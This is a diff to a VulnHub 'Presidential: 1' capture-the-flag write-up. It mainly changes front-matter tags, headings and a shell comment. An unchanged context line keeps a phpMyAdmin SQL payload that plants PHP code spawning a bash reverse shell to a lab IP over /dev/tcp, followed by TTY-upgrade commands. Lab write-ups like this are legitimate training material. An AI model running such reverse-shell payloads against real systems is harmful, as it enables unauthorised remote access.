@@ -1,9 +1,22 @@
-﻿---
+---
 description: >-
-  Presidential 1 VulnHub Linux machine writeup covering Web enumeration,
-  information leakage, Virtual Hosting, and Subdomain enumeration, with
-  practical commands, foothold analysis, and privilege escala
+  Presidential: 1 VulnHub Linux machine writeup covering Web Enumeration, Information Leakage,
+  Virtual Hosting, Subdomain Enumeration, with practical enumeration, exploitation, foothold,
+  and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - vulnhub
+  - vulnhub-machine
+  - linux
+  - presidential-1
+  - web-enumeration
+  - information-leakage
+  - virtual-hosting
+  - subdomain-enumeration
+  - cracking-hashes-user-pivoting
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +32,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -37,10 +50,10 @@ Skills:
 * Subdomain Enumeration
 * Abusing phpMyAdmin - LFI to RCE (abusing PHP ID sessions)
 * Cracking Hashes (User Pivoting)
-* Abusing Capabilities (tar cap/_dac/_read/_search+ep) /[Privilege Escalation]
+* Abusing Capabilities (tar cap_dac_read_search+ep) (Privilege Escalation)
 {% endhint %}
 
-## Reconnaissance:
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -48,7 +61,7 @@ Set up the workspace by creating three folders to store important content, explo
 
 <figure><img src="../../../.gitbook/assets/image (1932).png" alt=""><figcaption></figcaption></figure>
 
-**Recognition of IP address via arp-scan:**
+**IP address discovery with arp-scan:**
 
 Using the arp-scan command to detect the machine's IP address:
 
@@ -261,7 +274,7 @@ select '<?php system("bash -i >& /dev/tcp/192.168.71.128/443 0>&1"); ?>';
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
